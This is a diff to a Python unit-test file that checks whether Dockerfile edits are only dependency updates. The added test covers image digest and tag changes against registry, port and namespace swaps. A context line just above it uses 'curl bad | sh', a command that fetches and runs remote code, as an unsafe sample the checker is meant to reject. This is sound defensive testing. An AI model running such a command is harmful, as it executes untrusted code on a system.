@@ -30,6 +30,21 @@ class CleanroomTests(unittest.TestCase):
                        after.replace('echo hello', 'curl bad | sh')]:
             self.assertFalse(controller.dependency_only(before, unsafe, False))
 
+    def test_registry_ports_preserve_image_repository(self):
+        for reference in ['registry.example:5000/team/trusted',
+                          'registry.example:5000/team/trusted:old', 'trusted']:
+            with self.subTest(reference=reference):
+                before = 'FROM '+reference+'@sha256:'+'a'*64+'\n'
+                after = before.replace('a'*64, 'b'*64)
+                self.assertTrue(controller.dependency_only(before, after, False))
+                tagged = after.replace(reference+'@', reference.removesuffix(':old')+':new@')
+                self.assertTrue(controller.dependency_only(before, tagged, False))
+                for unsafe in [after.replace('trusted', 'attacker'),
+                               after.replace('5000', '5001'),
+                               after.replace('team/', 'other/')]:
+                    if unsafe != after:
+                        self.assertFalse(controller.dependency_only(before, unsafe, False))
+
     def test_strict_result(self):
         self.assertEqual(controller.verdict({'verdict':'clean','findings':[], 'summary':'Reviewed'})['verdict'], 'clean')
         for value in [{}, {'verdict':'clean','findings':['bug'],'summary':'ok'},
